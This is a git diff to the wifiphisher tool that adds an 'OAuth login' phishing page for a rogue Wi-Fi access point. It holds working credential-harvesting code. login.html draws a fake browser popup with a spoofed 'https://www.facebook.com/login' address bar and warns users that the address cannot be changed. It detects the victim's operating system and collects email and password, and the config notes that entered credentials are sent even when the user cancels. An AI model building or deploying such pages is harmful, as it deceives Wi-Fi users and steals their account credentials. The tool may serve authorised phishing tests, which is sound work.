@@ -1,0 +1,3717 @@
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/config.ini b/wifiphisher/data/phishing-pages/oauth-login/config.ini
+index 4a007860..f4053a53 100644
+--- a/wifiphisher/data/phishing-pages/oauth-login/config.ini
++++ b/wifiphisher/data/phishing-pages/oauth-login/config.ini
+@@ -1,6 +1,61 @@
+ [info]
+ Name: OAuth Login Page
+-Description: A free Wi-Fi Service asking for Facebook credentials to authenticate using OAuth
++Description: A free Wi-Fi Service asking for social network credentials to authenticate via OAuth.
+ 
+ [context]
+ organization:
++# Please avoid spaces in the end of each value. Some of them may not work if there is a space before or after the value.
++# To use Oauth login popup set the popup value to true or set it to false to work with the typical HTML form.
++# The Oauth popup currently is Compatible only with Windows and Mac-OS.
++# All the changes are affecting the connected users to the fake AP and not wifiphisher users.
++# If you want to add a page inside the popup go to template.html and add your code there. Then you can call your page inside login.html or any other page.
++popup: true
++# Unfortunately for the moment we don't have twitter login page but it will be available soon.
++# Choices for the twitter button are: disable or alert. If the value has been set to alert then once the users try to connect using twitter it will show him the message bellow.
++twitter_button: alert
++twitter_button_message: Twitter is not available for the moment!
++# The choice for Windows buttons are: hide or show. Those buttons are the buttons of minimizing and maximizing of the popup if the users OS is Windows. 
++windows_minimize_button: hide
++windows_maximize_button: hide
++# Choices for Mac-OS buttons are : hide or show. To show the buttons without doing their job set the value of macos_buttons to false.
++macos_minimize_button: show
++macos_zoom_button: show
++# Choices for macos_minimizing_behavior are: minimize or inpage.
++# Minimize will do a full minimizing in other words closing the popup (because it's only a js popup and we cannot minimize it really but we can only simulate it's behavior)
++# And inpage will do a minimize inside the web page and the title bar will still be shown there.
++macos_minimizing_behavior: minimize
++# To do a full minimizing (closing the popup) in Windows like Mac-OS remove // from windows_minimize_behavior and leave it empty like this: windows_minimizing_behavior:
++# To do an inpage minimizing like Mac-OS set the value bellow to // 
++windows_minimizing_behavior: //
++# Don't mix between hiding Mac-OS buttons and disabling them (they're still shown but they do nothing). in order to hide them you need to go above and for disabling them change the value bellow.
++# To disable Mac-OS buttons work (minimize and maximize/zoom) set the value to false. Please notice that close button in title bar is not affected.
++# As default the value of Mac-OS buttons needs to be empty to let the buttons work. like this: macos_buttons:
++macos_buttons:
++# Windows does not have any animations so they are always disabled by default.
++# Animation are enabled by default in Mac-OS. To disable them set the value bellow to false.
++macos_animation: true
++# Show a warning when the user click on the address bar (tries to see if the address bar is real). Change the value to false for disabling it.
++addressbar_warning: true
++# Modify the showed message when adressbar_warning is active.
++adressbar_warning_message: This is a protected website. The address cannot be changed!
++# The setting for facebook_cancel_button are : alert or redirect
++# Either we will show an alert to the user or we redirect him to a new page when he clicks on cancel button 
++# And if the user fills the required fields with informations (his credentials) then suddenly he regret his choice and tries to press cancel button for aborting the login process the popup will submit automatically his creds and cancel button will continue his work as normal (redirect or alert). 
++facebook_cancel_button: redirect
++# To change either the redirection or alert message change the values below.
++# If you want to add a ' in the word bellow (didn't) you have to go directly to the html page and put the alert message there.
++cancel_alert_message: User Didnt Sign In. No Internet access will be provided.
++cancel_redirect_message: Failed to login.
++#it's recommended to leave the settings bellow to default. Change them only when necessary
++popup_title: Facebook
++popup_movable: true
++popup_resizable: true  
++popup_maximized_movable: true
++popup_maximized_resizable: true  
++popup_width: 920
++popup_height: 423
++popup_minwidth: 800
++popup_minheight: 400             
++popup_position_left: 20
++popup_position_top: 50
++
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/fail.html b/wifiphisher/data/phishing-pages/oauth-login/html/fail.html
+new file mode 100644
+index 00000000..4456fe32
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/fail.html
+@@ -0,0 +1,6 @@
++<!DOCTYPE html>
++<meta charset="UTF-8">
++<html>
++<meta name="viewport" content="width=device-width, initial-scale=1">
++<p>{{cancel_redirect_message}} Please <a href="login.html"> Try again.</a> </p>
++</html>
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/index.html b/wifiphisher/data/phishing-pages/oauth-login/html/index.html
+index eff09a49..fa8d6e09 100644
+--- a/wifiphisher/data/phishing-pages/oauth-login/html/index.html
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/index.html
+@@ -1,25 +1,96 @@
++<!DOCTYPE html>
++<html>
++<head>
++<meta charset="UTF-8">
+ <!--
+-Copyright (c) 2019 by Andy Tran (http://codepen.io/andytran/pen/PwoQgO)
++Copyright (c) 2016 by Andy Tran (http://codepen.io/andytran/pen/PwoQgO)
+ Permission is hereby granted, free of charge, to any person obtaining a copy of this software and associated documentation files (the "Software"), to deal in the Software without restriction, including without limitation the rights to use, copy, modify, merge, publish, distribute, sublicense, and/or sell copies of the Software, and to permit persons to whom the Software is furnished to do so, subject to the following conditions:
+ The above copyright notice and this permission notice shall be included in all copies or substantial portions of the Software.
+ THE SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY, FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM, OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE SOFTWARE.
+ -->
+ 
+-<!DOCTYPE html>
+-<html>
+-
+-<head>
+   <meta charset="UTF-8">
+   <title>{{ organization }} Wi-Fi Service</title>
+-  <link rel="stylesheet" href="/static/css/reset.css">
+-  <link rel='stylesheet prefetch' href='/static/css/roboto.css'>
+-  <link rel='stylesheet prefetch' href='/static/css/font-awesome.min.css'>
+-  <link rel="stylesheet" href="/static/css/style.css">
+-  <script src='/static/js/jquery.min.js'></script>
+-  <script src="/static/js/index.js"></script>
++  <link rel="stylesheet" href="static/css/reset.css">
++  <link rel='stylesheet prefetch' href='static/css/roboto.css'>
++  <link rel='stylesheet prefetch' href='static/css/font-awesome.min.css'>
++  <link rel="stylesheet" href="static/css/style.css">
++  <script src='static/js/jquery.min.js'></script>
++  <script src="static/js/index.js"></script>
+ </head>
+ 
+-<body>
++<style>
++/*Do not remove this style part and put it in style.css because if you do you'll have some conflicts in the apperance of index.html and login.html*/
++/*Both style parts inside index.html and login.html will have conflicts if you put them together inside style.css*/
++body {
++  color: #666666;
++  font-family: 'RobotoDraft', 'Roboto', sans-serif;
++}
++
++/* Form Module */
++.form-module {
++  max-width: 320px;
++}
++.login-btn {
++  cursor: pointer;
++  background: #33b5e5;
++  width: 100%;
++  border: 0;
++  padding: 10px 15px;
++  color: #ffffff;
++  -webkit-transition: 0.3s ease;
++  transition: 0.3s ease;
++}
++
++
++</style>
++
++<script>
++function oauth_popup() {
++  var popup_enabled = {{ popup }};
++  if (popup_enabled === true) {
++    detect_os();
++  }
++  else {
++    return false;
++  }
++}
++</script>
++
++
++
++<script>
++/* If the popup value has been set to true then this script will do a OS discovery to the connected user browser and if he's OS is compatible with the JS popup then he will be redirected to the login page but if he's not then he will stay on this Oauth login page (the default one). */
++function detect_os() {
++
++var OSName="Unknown OS";
++if (navigator.appVersion.indexOf("Win")!=-1) OSName="Windows";
++if (navigator.appVersion.indexOf("Mac")!=-1) OSName="MacOS";
++if (navigator.appVersion.indexOf("X11")!=-1) OSName="UNIX";
++if (navigator.appVersion.indexOf("Linux")!=-1) OSName="Linux";
++
++
++
++if (OSName == "Windows") {
++window.location='login.html';
++    };
++if (OSName == "MacOS") {
++window.location='login.html';
++    };
++
++
++if (OSName == "Linux") {
++return false;
++    };
++
++if (OSName == "UNIX") {
++return false;
++    };
++}
++
++</script>
++
++<body onload="oauth_popup()">
+   <!-- Form Mixin-->
+   <!-- Input Mixin-->
+   <!-- Button Mixin-->
+@@ -50,7 +121,7 @@ <h2>Login using Facebook</h2>
+     <div class="modal-content">
+       <div class="modal-header">
+         <span class="close">×</span>
+-        <h2>Terms of Usage</h2>
++        <h2 style="color:darkslategray;font-size:18px;">Terms of Usage</h2>
+       </div>
+       <div class="modal-body">
+         <p>This is a {{ organization }} free Hotspot wireless internet Service (the “Service”) provided for use by
+@@ -108,4 +179,4 @@ <h2>Terms of Usage</h2>
+     </div>
+ </body>
+ 
+-</html>
+\ No newline at end of file
++</html>
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/login.html b/wifiphisher/data/phishing-pages/oauth-login/html/login.html
+new file mode 100644
+index 00000000..8f054899
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/login.html
+@@ -0,0 +1,568 @@
++<!DOCTYPE html>
++<html>
++<head>
++<meta charset="UTF-8">
++<!--
++Copyright (c) 2019 by Andy Tran (http://codepen.io/andytran/pen/PwoQgO)
++Permission is hereby granted, free of charge, to any person obtaining a copy of this software and associated documentation files (the "Software"), to deal in the Software without restriction, including without limitation the rights to use, copy, modify, merge, publish, distribute, sublicense, and/or sell copies of the Software, and to permit persons to whom the Software is furnished to do so, subject to the following conditions:
++The above copyright notice and this permission notice shall be included in all copies or substantial portions of the Software.
++THE SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY, FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM, OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE SOFTWARE.
++-->
++
++
++  <title>{{ organization }} Wi-Fi Service</title>
++  <link rel="stylesheet" href="static/css/reset.css">
++  <link rel='stylesheet prefetch' href='static/css/roboto.css'>
++  <link rel='stylesheet prefetch' href='static/css/font-awesome.min.css'>
++  <link rel="stylesheet" href="static/css/style.css">
++  <script src='static/js/jquery.min.js'></script>
++  <script src="static/js/index.js"></script>
++  <script src="static/js/jsframe.js"></script>
++</head>
++
++<style>
++body {
++  font-family: Arial, Helvetica, sans-serif;
++}
++
++h1 {
++  font-family: 'RobotoDraft', 'Roboto', sans-serif;
++  font-size: 38px;
++  letter-spacing:0.05px;
++  margin: 0;
++  color:#fff;
++  -webkit-font-smoothing: antialiased;
++}
++
++h4 {
++  font-family: 'RobotoDraft', 'Roboto', sans-serif;
++  color: #666666;
++  font-size: 14px;
++  -webkit-font-smoothing: antialiased;
++  -moz-osx-font-smoothing: grayscale;
++}
++
++input[type=text], input[type=password] {
++  width: 25%;
++  padding: 12px 20px;
++  margin: 8px 0;
++  display: inline-block;
++  border: 1px solid #ccc;
++  box-sizing: border-box;
++}
++
++.login-btn {
++	-moz-box-shadow:inset 0px 1px 0px 0px #7a8eb9;
++	-webkit-box-shadow:inset 0px 1px 0px 0px #7a8eb9;
++	box-shadow:inset 0px 1px 0px 0px #7a8eb9;
++	background:-webkit-gradient(linear, left top, left bottom, color-stop(0.05, #637aad), color-stop(1, #5972a7));
++	background:-moz-linear-gradient(top, #637aad 5%, #5972a7 100%);
++	background:-webkit-linear-gradient(top, #637aad 5%, #5972a7 100%);
++	background:-o-linear-gradient(top, #637aad 5%, #5972a7 100%);
++	background:-ms-linear-gradient(top, #637aad 5%, #5972a7 100%);
++	background:linear-gradient(to bottom, #637aad 5%, #5972a7 100%);
++	filter:progid:DXImageTransform.Microsoft.gradient(startColorstr='#637aad', endColorstr='#5972a7',GradientType=0);
++	background-color:#637aad;
++	border:1px solid #314179;
++	display:inline-block;
++	cursor:pointer;
++	color:#ffffff;
++	font-family:Arial;
++	font-size:13px;
++	font-weight:bold;
++	padding:7px 12px;
++	text-decoration:none;
++}
++.login-btn:hover {
++	background:-webkit-gradient(linear, left top, left bottom, color-stop(0.05, #5972a7), color-stop(1, #637aad));
++	background:-moz-linear-gradient(top, #5972a7 5%, #637aad 100%);
++	background:-webkit-linear-gradient(top, #5972a7 5%, #637aad 100%);
++	background:-o-linear-gradient(top, #5972a7 5%, #637aad 100%);
++	background:-ms-linear-gradient(top, #5972a7 5%, #637aad 100%);
++	background:linear-gradient(to bottom, #5972a7 5%, #637aad 100%);
++	filter:progid:DXImageTransform.Microsoft.gradient(startColorstr='#5972a7', endColorstr='#637aad',GradientType=0);
++	background-color:#5972a7;
++}
++.login-btn:active {
++	position:relative;
++	top:1px;
++}
++
++/* style inputs and link buttons */
++input,
++.btn {
++  width: 100%;
++  padding: 12px;
++  border: none;
++  border-radius: 4px;
++  margin: 5px 0;
++  opacity: 0.85;
++  display: inline-block;
++  font-size: 17px;
++  line-height: 20px;
++  text-decoration: none; /* remove underline from anchors */
++}
++
++input:hover,
++.btn:hover {
++  opacity: 1;
++}
++
++/* Form Module */
++.form-module {
++  max-width: 400px;
++}
++
++#btn1, #btn2  {
++color: #666666;
++text-align: center;
++position: absolute;
++bottom: 10px;
++right: 155px;
++}
++
++.close {
++bottom: -12px
++}
++
++.modal-header {
++    padding: 1px 20px;
++}
++
++
++</style>
++
++<script>
++/*This JS script will Detect the connected user OS and show its corresponding popup login */
++function detect_os() {
++
++var OSName="Unknown OS";
++if (navigator.appVersion.indexOf("Win")!=-1) OSName="Windows";
++if (navigator.appVersion.indexOf("Mac")!=-1) OSName="MacOS";
++if (navigator.appVersion.indexOf("X11")!=-1) OSName="UNIX";
++if (navigator.appVersion.indexOf("Linux")!=-1) OSName="Linux";
++
++if (OSName == "Windows") {
++    windows_popup();
++    };
++if (OSName == "MacOS") {
++    macos_popup();
++    };
++
++
++if (OSName == "Linux") {
++    window.location='index.html';
++    };
++
++if (OSName == "UNIX") {
++    window.location='index.html';
++    };
++}
++
++</script>
++
++
++<script>
++// Twitter and google+ login pages will be available soon in the next coming updates
++
++/* This section is for twitter button action and the values can be changed in config.ini So what it does is when the value of twitter button has been set to "alert" and once someone try's to connect using twitter we will show him this alert (the alert message is customizable in config.ini) but if twitter button has been clicked and the value has been set to disabled then it will do nothing and that will be force the user to login using facebook */
++
++function twitter_button() {
++	var twitter_button_behavior = "{{twitter_button}}";
++	if (twitter_button_behavior === "alert") {
++  	alert("{{twitter_button_message}}");
++}
++	else if (twitter_button_behavior === "disable") {
++      return false;
++}
++/* The last else is intended for wifiphisher user if he's entered a wrong value in config.ini then automatically the twitter button will do nothing */
++  else {
++    return false;
++  }
++}
++
++
++</script>
++
++<script>
++/*This part belongs to the cancel button inside the facebook popup. And we have two choices either to show the end user an alert when he's pressing the cancel button or redirecting him to a new page contaning a fail message*/
++
++function facebook_cancel() {
++	var facebook_cancel_button = "{{facebook_cancel_button}}";
++	if (facebook_cancel_button === "alert") {
++ 		alert ("{{cancel_alert_message}}");
++	}
++	else if (facebook_cancel_button === "redirect") {
++ 		window.location='fail.html';
++	}
++	else {
++ 		window.location='fail.html';
++	}	
++ }
++
++</script>
++
++
++<script>
++/* This part is for showing an alert if the user tries to change the website in the address bar of the popup*/
++
++function addressbar_alert() {
++	var addressbar_behavior = {{addressbar_warning}};
++	if (addressbar_behavior === true){
++  		alert ("{{adressbar_warning_message}}");
++ }
++	else if (addressbar_behavior === false){
++		return false;
++ }
++}
++</script>
++
++<script>
++
++// Please Don't mess with the js functions the customization choices are available in config.ini
++/* Bellow is the html page of the popup. I used innerHTML instead of iframe because in some slow computers the js popup can not be dragged fastly and they lag.*/
++
++const popup_html_page =  '<div id="navwrapper">' +
++'<table border="1" style="width: 100%; border-collapse: collapse; background-color: #fdfdfd;">' +
++'<tbody>' +
++'<tr style="height: 10px;">' +
++'<td style="width: 100%; height: 10px;"><img src="static/ssl.png" alt="" width="16" height="16" /><span style="color: black; font-size:17px" onclick="addressbar_alert()">https</span><span onclick="addressbar_alert()" style="color: black; font-size:17px">://www.facebook.com/login</span></td>' +
++'</tr>' +
++'</tbody>' +
++'</table>' +
++'<div id="navbar">' +
++'<h1 class="logowrapper">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;F<span style="letter-spacing: 0.05px;">a</span><span style="letter-spacing: 0.05px;">c</span><span style="letter-spacing: 0.05px;">eb</span><span style="letter-spacing: 0.05px;">ook</span></h1>' +
++'<p><span style="letter-spacing: 0.05px;"></span></p>' +
++'<p><span style="letter-spacing: 0.05px;"></span></p>' +
++'<p style="text-align: left;"></p>' +
++'</div>' +
++'</div>' +
++'<div class="container"><b></b></div>' +
++'<div class="container" style="text-align: left;"><b></b></div>' +
++'<br />' +
++'<br />' +
++'<br />' +
++'<div class="container"  style="top: 1%; position: relative;text-align:center ;right:16% ;font-size:16px;margin-top: 15px; padding: 13px 10px 10px 0;""><b></b>&nbsp; &nbsp;Log in with your Facebook account:</div>' +
++'<div class="container" style="text-align: center;"><b></b></div>' +
++'<br />' +
++'<form name="theform" class="theform" method="post" action="oauth.html">' +
++'<div class="container" style="top: 30%; position: relative;text-align: center; font-size:15px;"><label for="wfphshr-username">&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Email or Phone:&nbsp; &nbsp; </label>&nbsp;<input type="text" placeholder="Enter your Email or Phone number" minlength="3" name="wfphshr-username" required="" style="font-size:12px;"/></div>' +
++'<div class="container" style="top: 20%; position: relative;text-align: center; font-size:15px;"><label for="wfphshr-password">&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;Password:&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;</label>&nbsp;<input type="password" minlength="4" placeholder="Enter Password" name="wfphshr-password" required="" style="font-size:12px;"/></div>' +
++'<div class="container" style="text-align: right;">&nbsp; &nbsp; &nbsp;</div>' +
++'<br />' +
++'<br />' +
++'<br />' +
++'<footer>' +
++'<br />' +
++'<div class="container" style="text-align: left;">' +
++'<table style="height: 43px; width: 100%; border-collapse: collapse; border-color: Lightgrey; background-color: #f5f5f7; border-style: hidden;">' +
++'<tbody>' +
++'<tr style="height: 43px;">' +
++'<td style="width: 100%; height: 43px; text-align: right;"><button style="margin-right: 5px" onclick="facebook_cancel()">Cancel</button>&nbsp;<button class="login-btn">Log In</button></td>' +
++'</tr>' +
++'</tbody>' +
++'</table>' +
++'</footer>' +
++'</div>' +
++'</form>'
++
++    function windows_popup() {
++
++        const jsFrame = new JSFrame();
++        const frames = [];
++        for (let i = 0; i < 1; i++) {
++            const frame = jsFrame.create({
++                name: `Win${i}`,
++                title: `{{popup_title}}`,
++                left:{{popup_position_left}} , top:{{popup_position_top}}, width:{{popup_width}}, height:{{popup_height}},
++				minWidth:{{popup_minwidth}}, minHeight:{{popup_minheight}},
++                appearanceName: 'redstone',
++				smoothResizeOnIframe:true,
++                style: {
++                    overflow: 'hidden'
++                },
++                html: popup_html_page
++            }).show();
++			
++			frame.{{windows_maximize_button}}FrameComponent('maximizeButton');
++			frame.{{windows_minimize_button}}FrameComponent('minimizeButton');
++                frame.setMovable({{popup_movable}});
++                frame.setResizable({{popup_resizable}});
++
++            frame.on('minimizeButton', 'click', (_frame, evt) => {
++
++                frame.hideFrameComponent('minimizeButton');
++                frame.showFrameComponent('deminimizeButton');
++		{{windows_minimizing_behavior}}_frame.closeFrame();
++
++                const force = true;
++
++                _frame.extra.__restore_info = {
++                    org_left: _frame.getLeft(),
++                    org_top: _frame.getTop(),
++                    org_width: _frame.getWidth(),
++                    org_height: _frame.getHeight()
++                };
++
++                _frame.setSize(_frame.getWidth(), 30, force);
++                _frame.setResizable(true);
++
++
++            });
++            frame.on('deminimizeButton', 'click', (_frame, evt) => {
++
++                _frame.showFrameComponent('minimizeButton');
++                _frame.hideFrameComponent('deminimizeButton');
++
++                const force = true;
++                _frame.setSize(_frame.extra.__restore_info.org_width, _frame.extra.__restore_info.org_height, force);
++
++            });
++
++            frame.on('maximizeButton', 'click', (_frame, evt) => {
++
++                _frame.extra.__restore_info = {
++                    org_left: _frame.getLeft(),
++                    org_top: _frame.getTop(),
++                    org_width: _frame.getWidth(),
++                    org_height: _frame.getHeight()
++                };
++
++                frame.hideFrameComponent('maximizeButton');
++                frame.showFrameComponent('restoreButton');
++
++                frame.setPosition(0, 0);
++                frame.setSize(window.innerWidth - 2, window.innerHeight - 2, true);
++
++                frame.setMovable({{popup_maximized_movable}});
++                frame.setResizable({{popup_maximized_resizable}});
++
++
++            });
++
++            frame.on('restoreButton', 'click', (_frame, evt) => {
++
++                frame.setMovable(true);
++                frame.setResizable(true);
++
++                _frame.setPosition(_frame.extra.__restore_info.org_left, _frame.extra.__restore_info.org_top);
++
++                const force = true;
++                _frame.setSize(_frame.extra.__restore_info.org_width, _frame.extra.__restore_info.org_height, force);
++
++                _frame.showFrameComponent('maximizeButton');
++                _frame.hideFrameComponent('restoreButton');
++
++
++            });
++            frame.on('closeButton', 'click', (_frame, evt) => {
++                _frame.closeFrame();
++            });
++            frames.push(frame);
++        }
++        frames[0].requestFocus();
++
++
++
++    }
++
++
++
++	function macos_popup() {
++       		const jsFrame = new JSFrame();		
++		const frames = [];
++
++        for (let i = 0; i < 1; i++) {
++            const frame = jsFrame.create({
++                name: `Win${i}`,
++                title: `{{popup_title}}`,
++                left:{{popup_position_left}} , top:{{popup_position_top}}, width:{{popup_width}}, height:{{popup_height}},
++				minWidth:{{popup_minwidth}}, minHeight:{{popup_minheight}},
++                appearanceName: 'yosemite',
++				smoothResizeOnIframe:true,
++                style: {
++                    overflow: 'hidden'
++                },
++                html: popup_html_page
++            }).show();
++			
++
++                frame.{{macos_minimize_button}}FrameComponent('minimizeButton');
++                frame.{{macos_zoom_button}}FrameComponent('zoomButton');
++                frame.setMovable({{popup_movable}});
++                frame.setResizable({{popup_resizable}});
++
++
++            frame.{{macos_buttons}}setControl({
++                styleDisplay:'inline',
++                maximizeButton: 'zoomButton',
++                demaximizeButton: 'dezoomButton',
++                minimizeButton: 'minimizeButton',
++                deminimizeButton: 'deminimizeButton',
++                hideButton: 'closeButton',
++                animation: {{macos_animation}},
++                animationDuration: 150,
++
++            });
++
++            frame.on('zoomButton', 'click', (_frame, evt) => {
++
++               _frame.extra.__restore_info = {
++                    org_left: _frame.getLeft(),
++                    org_top: _frame.getTop(),
++                    org_width: _frame.getWidth(),
++                    org_height: _frame.getHeight()
++                };
++
++                frame.setPosition(0, 0);
++                frame.setSize(window.innerWidth - 2, window.innerHeight - 2, true);
++
++                frame.hideFrameComponent('zoomButton');
++                frame.showFrameComponent('dezoomButton');
++
++                frame.setMovable({{popup_maximized_movable}});
++                frame.setResizable({{popup_maximized_resizable}});
++
++
++            });
++
++
++   frame.on('dezoomButton', 'click', (_frame, evt) => {
++
++                  _frame.setPosition(_frame.extra.__restore_info.org_left, _frame.extra.__restore_info.org_top);
++
++                const force = true;
++                _frame.setSize(_frame.extra.__restore_info.org_width, _frame.extra.__restore_info.org_height, force);
++                frame.hideFrameComponent('dezoomButton');
++                frame.showFrameComponent('zoomButton');
++
++                frame.setMovable({{popup_movable}});
++                frame.setResizable({{popup_resizable}});
++
++
++            });
++
++
++            frame.on('{{macos_minimizing_behavior}}Button', 'click', (frame, evt) => {
++   	     frame.control.doHide({
++                callback: (frame, info) => {               
++                    frame.closeFrame();
++                }
++            });  });
++
++            frame.control.on('hid', (frame, info) => {
++                frame.closeFrame();
++            });
++
++
++
++
++            frames.push(frame);
++        }
++        frames[0].requestFocus();
++    }
++
++
++</script>
++
++
++
++<body style="-moz-user-select: none; -webkit-user-select: none; -ms-user-select:none; user-select:none;-o-user-select:none;">
++  <!-- Form Mixin-->
++  <!-- Input Mixin-->
++  <!-- Button Mixin-->
++  <!-- Pen Title-->
++
++  <div class="pen-title">
++    <h4>Log into your Facebook account to connect to the Internet</h4><span style="color: #666666">A simple, no frills {{ organization }} Wi-Fi service.</span>
++  </div>
++  <!-- Form Module-->
++  <div class="module form-module">
++    <div class="form">
++    </div>
++    <div class="form">
++    <div class="row">
++      <h2 style="text-align:center">Login with Social Media</h2>
++      <div class="vl">
++      </div>
++
++      <div class="col">
++        <a  onclick="detect_os()" class="fb btn">
++          Login with Facebook
++        </a>
++        <a onclick="twitter_button()" class="twitter btn">
++          Login with Twitter
++        </a>
++
++      </div>
++    </div>
++    <div style="text-align:center"><a id="btn1">Terms of Usage</a></div>
++  </div>
++
++
++  <!-- The Modal -->
++  <div id="myModal" class="modal">
++
++    <!-- Modal content -->
++    <div class="modal-content">
++      <div class="modal-header">
++        <span class="close">×</span>
++        <h2 style="color:darkslategray">Terms of Usage</h2>
++      </div>
++      <div style="color: #666666" class="modal-body">
++        <p>This is a {{ organization }} free Hotspot wireless internet Service (the “Service”) provided for use by
++          customers. All users are required to log-in individually as an independent user.</p>
++        <p>
++          The Service is made available provided:
++        </p>
++        <p>
++          (a) You do not use the Service for anything unlawful, immoral or improper;
++        </p>
++        <p>
++          (b) You do not use the Service to make offensive or nuisance communications in whatever form. Such usage
++          includes posting, transmitting, uploading, downloading or otherwise facilitating any content that is
++          unlawful, defamatory, threatening, a nuisance, obscene, hateful, abusive, harmful (including but not limited
++          to viruses, corrupted files, or any other similar software or programs), a breach of privacy, or which is
++          otherwise objectionable;
++        </p>
++        <p>
++          (c) You do not use the Service to harm or attempt to harm minors in any way;
++        </p>
++        <p>
++          (d) You do not act nor knowingly permit others to act in such a way that the operation of the Service or our
++          systems will be jeopardized or impaired;
++        </p>
++        <p>
++          (e) You do not use abusive or threatening behavior towards other users of the Service, members of our staff
++          or any person in the vicinity of a Wireless LAN Hotspot;
++        </p>
++        <p>
++          (f) You do not use the Service to access or use content in a way that infringes the rights of others;
++        </p>
++        <p>
++          (g) The Service is used in accordance with any third party policies for acceptable use or any relevant
++          internet standards (where applicable).
++        </p>
++        <p>
++          (h) You agree not to resell or re-broadcast any aspect of the Service, whether for profit or otherwise. You
++          accept that your entitlement to use the Service is for your personal use only and that you shall not be
++          entitled to transfer your entitlement to use the Service to any other person or allow any other person to
++          make use of the Service or of any username or password or other entitlement supplied to you in connection
++          with the Service.
++        </p>
++        <p>
++          (i) You also agree not to modify the Unit or use the Service for any fraudulent purpose, or in such a way as
++          to create damage or risk to our business, reputation, employees, subscribers, facilities, third parties or to
++          the public generally.
++        </p>
++        <p>
++          (j) You have no proprietary or ownership rights to any username or password or to a specific IP address, or
++          e-mail address assigned to you or your Unit. We may change such addresses at any time or deactivate or
++          suspend Service to any address without prior notice to you if we suspect any unlawful or fraudulent use of
++          the services.
++        </p>
++      </div>
++    </div>
++</body>
++
++</html>
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/oauth.html b/wifiphisher/data/phishing-pages/oauth-login/html/oauth.html
+index 117cc9ac..abe2d741 100644
+--- a/wifiphisher/data/phishing-pages/oauth-login/html/oauth.html
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/oauth.html
+@@ -1 +1,4 @@
+-<p>Oops, an error occured! Our engineers were notified. Please be patient as we are working on it.</p>
++<!DOCTYPE html>
++<meta charset="UTF-8">
++<html><p>Oops, an error occured! Our engineers were notified. Please be patient as we are working on it.</p>
++</html>
+diff --git a/wifiphisher/data/phishing-pages/oauth-login/html/static/css/font-awesome.css b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/font-awesome.css
+new file mode 100644
+index 00000000..ee906a81
+--- /dev/null
++++ b/wifiphisher/data/phishing-pages/oauth-login/html/static/css/font-awesome.css
+@@ -0,0 +1,2337 @@
++/*!
++ *  Font Awesome 4.7.0 by @davegandy - http://fontawesome.io - @fontawesome
++ *  License - http://fontawesome.io/license (Font: SIL OFL 1.1, CSS: MIT License)
++ */
++/* FONT PATH
++ * -------------------------- */
++@font-face {
++  font-family: 'FontAwesome';
++  src: url('../fonts/fontawesome-webfont.eot?v=4.7.0');
++  src: url('../fonts/fontawesome-webfont.eot?#iefix&v=4.7.0') format('embedded-opentype'), url('../fonts/fontawesome-webfont.woff2?v=4.7.0') format('woff2'), url('../fonts/fontawesome-webfont.woff?v=4.7.0') format('woff'), url('../fonts/fontawesome-webfont.ttf?v=4.7.0') format('truetype'), url('../fonts/fontawesome-webfont.svg?v=4.7.0#fontawesomeregular') format('svg');
++  font-weight: normal;
++  font-style: normal;
++}
++.fa {
++  display: inline-block;
++  font: normal normal normal 14px/1 FontAwesome;
++  font-size: inherit;
++  text-rendering: auto;
++  -webkit-font-smoothing: antialiased;
++  -moz-osx-font-smoothing: grayscale;
++}
++/* makes the font 33% larger relative to the icon container */
++.fa-lg {
++  font-size: 1.33333333em;
++  line-height: 0.75em;
++  vertical-align: -15%;
++}
++.fa-2x {
++  font-size: 2em;
++}
++.fa-3x {
++  font-size: 3em;
++}
++.fa-4x {
++  font-size: 4em;
++}
++.fa-5x {
++  font-size: 5em;
++}
++.fa-fw {
++  width: 1.28571429em;
++  text-align: center;
++}
++.fa-ul {
++  padding-left: 0;
++  margin-left: 2.14285714em;
++  list-style-type: none;
++}
++.fa-ul > li {
++  position: relative;
++}
++.fa-li {
++  position: absolute;
++  left: -2.14285714em;
++  width: 2.14285714em;
++  top: 0.14285714em;
++  text-align: center;
++}
++.fa-li.fa-lg {
++  left: -1.85714286em;
++}
++.fa-border {
++  padding: .2em .25em .15em;
++  border: solid 0.08em #eeeeee;
++  border-radius: .1em;
++}
++.fa-pull-left {
++  float: left;
++}
++.fa-pull-right {
++  float: right;
++}
++.fa.fa-pull-left {
++  margin-right: .3em;
++}
++.fa.fa-pull-right {
++  margin-left: .3em;
++}
++/* Deprecated as of 4.4.0 */
++.pull-right {
++  float: right;
++}
++.pull-left {
++  float: left;
++}
++.fa.pull-left {
++  margin-right: .3em;
++}
++.fa.pull-right {
++  margin-left: .3em;
++}
++.fa-spin {
++  -webkit-animation: fa-spin 2s infinite linear;
